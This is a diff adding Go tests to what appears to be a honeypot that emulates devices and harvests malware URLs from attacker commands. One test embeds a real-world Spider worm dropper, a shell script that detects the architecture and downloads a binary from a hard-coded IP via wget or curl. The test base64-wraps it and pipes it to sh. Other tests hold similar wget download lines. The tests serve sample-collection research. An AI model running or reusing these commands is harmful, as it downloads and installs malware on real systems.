@@ -3,6 +3,7 @@ package holodeck
 import (
 	"bytes"
 	"context"
+	"encoding/base64"
 	"net/http"
 	"slices"
 	"strings"
@@ -249,5 +250,111 @@ func TestHarvestHTTPRequestURLsFilteringAndDedupe(t *testing.T) {
 	h.WaitURLFetches()
 	if !slices.Contains(fetcher.fetched(), jawsURL) {
 		t.Errorf("expected schemeless wget URL %q to be harvested, got %v", jawsURL, fetcher.fetched())
+	}
+}
+
+func TestHarvestBase64ParameterizedDropperOnWindows(t *testing.T) {
+	ctx := t.Context()
+	st, err := store.Open(ctx, "")
+	if err != nil {
+		t.Fatalf("open store: %v", err)
+	}
+	t.Cleanup(func() { _ = st.Close() }) //nolint:errcheck // test cleanup
+
+	nt351, err := windows11.NewNT351(nil, windows11.Config{})
+	if err != nil {
+		t.Fatalf("NewNT351: %v", err)
+	}
+
+	// Real-world multi-arch Spider worm dropper wrapped in base64 (incident http-b602ced25eb5-8a07).
+	script := `a=X316b;b=0eda;echo $a$b;A=$(uname -m);B=;case $A in x86_64|amd64)A=x86_64;;i?86)A=x86;;armv7*)A=armv7l;;armv6*)A=armv6l;;aarch64|arm64)A=aarch64;;mips*)A=mips;B=mipsel;;ppc*)A=powerpc;;esac;for X in $A $B;do rm -f /dev/.sp;wget -qO /dev/.sp http://45.198.224.34:48180/spider.$X||curl -fsSL -o /dev/.sp http://45.198.224.34:48180/spider.$X;done`
+	cmd := "echo " + base64.StdEncoding.EncodeToString([]byte(script)) + "|base64 -d|sh"
+
+	elf64 := append([]byte("\x7fELF\x02\x01\x01"), bytes.Repeat([]byte("SPIDER"), 16)...)
+	const x64URL = "http://45.198.224.34:48180/spider.x86_64"
+	const x86URL = "http://45.198.224.34:48180/spider.x86"
+	fetcher := &fakeURLFetcher{
+		replies: map[string]*fetch.Response{
+			x64URL: {URL: x64URL, Code: http.StatusOK, Status: "200 OK", Body: elf64},
+			x86URL: {URL: x86URL, Code: http.StatusOK, Status: "200 OK", Body: elf64},
+		},
+	}
+
+	var mu sync.Mutex
+	var uploaded []string
+	h := New(Config{
+		Store:   st,
+		Env:     nt351,
+		Fetcher: fetcher,
+		OnSample: func(p, srcURL string, _, _ []byte) {
+			mu.Lock()
+			uploaded = append(uploaded, p+"@"+srcURL)
+			mu.Unlock()
+		},
+	})
+
+	res := h.Exec(ctx, &ExecRequest{
+		AuthMethod: "http/openwrt-webapi",
+		User:       "root",
+		RemoteAddr: "124.152.241.3:41234",
+		LocalAddr:  "74.208.253.60:80",
+		Cmd:        cmd,
+		StartTime:  time.Now().UTC(),
+	})
+	h.WaitURLFetches()
+
+	got := fetcher.fetched()
+	wantFetched := []string{
+		"http://45.198.224.34:48180/spider.x86_64",
+		"http://45.198.224.34:48180/spider.x86",
+		"http://45.198.224.34:48180/spider.armv7l",
+		"http://45.198.224.34:48180/spider.armv6l",
+	}
+	slices.Sort(got)
+	slices.Sort(wantFetched)
+	if !slices.Equal(got, wantFetched) {
+		t.Fatalf("fetched = %v, want %v", got, wantFetched)
+	}
+	for _, u := range got {
+		if strings.Contains(u, "$") {
+			t.Errorf("unexpanded variable URL fetched: %q", u)
+		}
+	}
+
+	mu.Lock()
+	gotUploaded := slices.Clone(uploaded)
+	mu.Unlock()
+	if !slices.Contains(gotUploaded, "spider.x86_64@"+x64URL) || !slices.Contains(gotUploaded, "spider.x86@"+x86URL) {
+		t.Errorf("uploaded = %v, want spider.x86_64 and spider.x86", gotUploaded)
+	}
+
+	events, err := st.ListEvents(ctx, res.SID)
+	if err != nil {
+		t.Fatal(err)
+	}
+	xferCount := 0
+	for _, ev := range events {
+		if ev.Kind == "xfer" && strings.Contains(ev.Output, "tool=url-fetch") {
+			xferCount++
+		}
+	}
+	if xferCount != len(wantFetched) {
+		t.Errorf("url-fetch xfer events = %d, want %d (events=%+v)", xferCount, len(wantFetched), events)
+	}
+}
+
+func TestExtractInputURLsSkipsUnexpandedVariables(t *testing.T) {
+	// Unknown variable must never be fetched literally.
+	if got := extractInputURLs("wget http://45.198.224.34/bot.$UNKNOWN", nil); len(got) != 0 {
+		t.Errorf("unknown var expanded to %v, want empty", got)
+	}
+	// Direct for-loop and $(uname -m) templates expand cleanly.
+	gotFor := extractInputURLs(`for a in mips arm7; do wget http://45.198.224.34/b.$a; done`, nil)
+	if !slices.Equal(gotFor, []string{"http://45.198.224.34/b.mips", "http://45.198.224.34/b.arm7"}) {
+		t.Errorf("for-loop URLs = %v", gotFor)
+	}
+	gotUname := extractInputURLs(`wget http://45.198.224.34/p.$(uname -m)`, nil)
+	if len(gotUname) != 4 || gotUname[0] != "http://45.198.224.34/p.x86_64" {
+		t.Errorf("uname -m URLs = %v", gotUname)
 	}
 }
